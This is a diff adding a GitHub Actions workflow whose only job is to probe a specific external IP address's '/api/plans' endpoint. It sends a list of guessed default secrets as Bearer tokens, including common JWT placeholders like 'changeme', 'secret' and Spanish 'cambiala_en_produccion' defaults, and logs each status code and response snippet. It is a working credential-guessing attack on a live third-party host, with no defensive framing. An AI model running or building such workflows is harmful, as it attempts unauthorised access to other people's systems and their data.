@@ -1,0 +1,84 @@
+name: hvtok1
+on: workflow_dispatch
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          B=http://82.25.93.122:3001/api/plans
+          echo CTRL $(curl -sS -m 10 -o /tmp/b -w '%{http_code}' "$B") $(cat /tmp/b)
+          while IFS=$'\t' read -r si pi tok; do
+            [ -z "$tok" ] && continue
+            out=$(curl -sS -m 10 -w '\t%{http_code}' -H "Authorization: Bearer $tok" "$B" 2>/dev/null)
+            code=${out##*$'\t'}; body=${out%$'\t'*}
+            echo "$code $si $pi ${tok:0:24} ${body:0:180}"
+          done <<'TOKENS'
+          0	0	mi_clave_super_secreta_e_indescifrable
+          0	1	mi_clave_super_secreta_e_indescifrable
+          0	2	mi_clave_super_secreta_e_indescifrable
+          0	3	mi_clave_super_secreta_e_indescifrable
+          0	4	mi_clave_super_secreta_e_indescifrable
+          1	0	tu_clave_jwt_secreta_cambiala_en_produccion_12345
+          1	1	tu_clave_jwt_secreta_cambiala_en_produccion_12345
+          1	2	tu_clave_jwt_secreta_cambiala_en_produccion_12345
+          1	3	tu_clave_jwt_secreta_cambiala_en_produccion_12345
+          1	4	tu_clave_jwt_secreta_cambiala_en_produccion_12345
+          2	0	tu_clave_secreta_super_segura_cambiala_en_produccion
+          2	1	tu_clave_secreta_super_segura_cambiala_en_produccion
+          2	2	tu_clave_secreta_super_segura_cambiala_en_produccion
+          2	3	tu_clave_secreta_super_segura_cambiala_en_produccion
+          2	4	tu_clave_secreta_super_segura_cambiala_en_produccion
+          3	0	encripcionsecreta
+          3	1	encripcionsecreta
+          3	2	encripcionsecreta
+          3	3	encripcionsecreta
+          3	4	encripcionsecreta
+          4	0	tokenSecreto
+          4	1	tokenSecreto
+          4	2	tokenSecreto
+          4	3	tokenSecreto
+          4	4	tokenSecreto
+          5	0	AAAAAAAAAAAAAAAA
+          5	1	AAAAAAAAAAAAAAAA
+          5	2	AAAAAAAAAAAAAAAA
+          5	3	AAAAAAAAAAAAAAAA
+          5	4	AAAAAAAAAAAAAAAA
+          6	0	kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          6	1	kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          6	2	kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          6	3	kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          6	4	kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+          7	0	jwt_secret
+          7	1	jwt_secret
+          7	2	jwt_secret
+          7	3	jwt_secret
+          7	4	jwt_secret
+          8	0	JWT_SECRET
+          8	1	JWT_SECRET
+          8	2	JWT_SECRET
+          8	3	JWT_SECRET
+          8	4	JWT_SECRET
+          9	0	secret
+          9	1	secret
+          9	2	secret
+          9	3	secret
+          9	4	secret
+          10	0	1234567890
+          10	1	1234567890
+          10	2	1234567890
+          10	3	1234567890
+          10	4	1234567890
+          11	0	changeme
+          11	1	changeme
+          11	2	changeme
+          11	3	changeme
+          11	4	changeme
+          none	0	NONE
+          none	1	NONE
+          none	2	NONE
+          none	3	NONE
+          none	4	NONE
+          none	5	NONE
+          none	6	NONE
+          none	7	NONE
+          TOKENS
